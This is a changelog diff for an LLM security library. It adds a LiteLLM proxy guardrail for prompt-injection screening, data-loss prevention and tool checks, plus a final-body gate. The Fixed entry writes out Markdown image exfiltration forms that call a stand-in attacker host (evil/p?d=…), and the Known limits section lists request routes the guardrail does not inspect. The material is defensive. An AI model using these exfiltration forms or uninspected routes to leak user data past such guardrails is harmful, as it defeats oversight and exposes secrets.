@@ -4,8 +4,26 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 
 ## [Unreleased]
 
+### Added
+- LiteLLM proxy guardrail: `agentsec.integrations.litellm.AgentsecGuardrail` applies prompt-injection screening, DLP, ToolGuard (tool allowlist, argument rules, taint), OutputGuard and the hash-chained audit log to LiteLLM requests and answers (chat, completions, Responses, Anthropic messages, embeddings; streamed or not), in `enforce` or `monitor` mode. Starts only on LiteLLM 1.113.0 and 1.113.0rc1 (the v1.113.0-rc.1 image); see docs/LITELLM.md and `examples/litellm/`.
+- It fails closed: bad or weakening settings stop startup; a check error or timeout refuses the request; streams are buffered, checked whole and replayed unchanged or refused before the first byte; request fields, tool shapes, hosted-tool switches and stream framing it does not understand are refused, not passed.
+- Final-body gate: a second check of the body LiteLLM sends to the provider, after its provider mappers (joined text, decoded tool arguments, merged `extra_body`, chat-template prompts, added or renamed hosted tools) and before the send. It wraps LiteLLM's internal `Logging.pre_call` and refuses with HTTP 400 `[agentsec:final_body]` on a DLP redact or block match (redact refuses here), injection, a provider-run tool the policy does not name, a file reference or inline media while upstream DLP acts, or a check it cannot finish (`timeout`, `size_limit`, `unreadable`, `error`); audited `litellm_final_body_blocked`. The request hook stays the first check and the only place that redacts. A tripwire withholds the answer (HTTP 500 `[agentsec:final_body_unchecked]`, `litellm_final_body_unchecked`) to a call that went upstream without passing the gate; cache hits and mocks pass, audited. Monitor mode audits and passes.
+- Startup refuses any LiteLLM other than 1.113.0 and 1.113.0rc1 (the gate patches an internal method; every upgrade needs an agentsec change), and `LITELLM_RUST_FIRST` or `_LITELLM_GATEWAY_SUPERVISED` set to any value (LiteLLM's Rust gateway, which runs no Python hooks). The preflight checks both.
+- `agentsec_unguarded_call_types` accepts either spelling of a call type (`transcription`, `atranscription`) and exempts it in both the request hook and the gate; a name whose other spelling is a checked call type (`aanthropic_messages`) stops startup.
+- `python -m agentsec.integrations.litellm_preflight`: checks the LiteLLM config with LiteLLM's own parsers before start, so a guardrail entry LiteLLM would skip never starts an unguarded proxy. The example Docker image runs it as its entrypoint.
+
+- The gate avoids refusing what the request hook passed: a chat-template prompt is screened one message at a time; weak injection signals in strings the request hook screened apart do not add up after a mapper joins them (text parts, tool descriptions, merged system turns, Gemini and bridge routes); decoded JSON values may start with a `## System` heading; LiteLLM's watsonx `token` copy of the call's own bearer is not DLP-matched; call types in `agentsec_unguarded_call_types` pass the tripwire; text over the scan limit is scanned in overlapping windows by both layers instead of refused.
+
+### Changed
+- Injection scanner: GitHub's own Actions status badge link (`.../actions/workflows/<f>/badge.svg?branch=...`) is no longer an `exfil_markdown` hit; look-alike hosts and other badge services still are.
+
 ### Fixed
 - `InjectionScanner`: the `exfil_markdown` signal now flags three Markdown image forms that still make a renderer fetch an attacker URL with a query: an image whose alt text holds brackets or another image (`![x ![b](u) y](https://evil/p?d=…)`), an angle-bracket or space-led destination (`![x](<https://evil/p?d=…>)`), and a reference-style image (`![x][r]` or `![r]` with `[r]: https://evil/p?d=…`). The reference check does not match labels, so text with any image reference and an unrelated reference definition that has a query is flagged too.
+
+### Known limits (LiteLLM guardrail)
+- Credential header values and a top-level `api_key` are not checked; DLP is pattern-based; routes LiteLLM runs no guardrail hooks for are closed only by `general_settings.allowed_routes`; provider headers on streamed answers are not checked. See docs/LITELLM.md.
+- The final-body gate sees only bodies passed to `pre_call`. Providers that send without it (`CustomLLM`) are caught by the tripwire only after the send. Not seen by either: re-sends after a provider error without a new `pre_call`, `stream` set after `pre_call`, a Router fallback sent without `pre_call` after a checked first attempt, realtime and WebSocket frames, the MCP handler, raw and multipart pass-through. In chat-template prompts, a fake delimiter split across two content parts is not caught by the gate.
+- ChatML or `[INST]` prompts a client templated itself and sent to `/v1/completions` are refused as injection; send messages to `/v1/chat/completions` instead.
 
 ## [0.17.1] - 2026-12-05
 
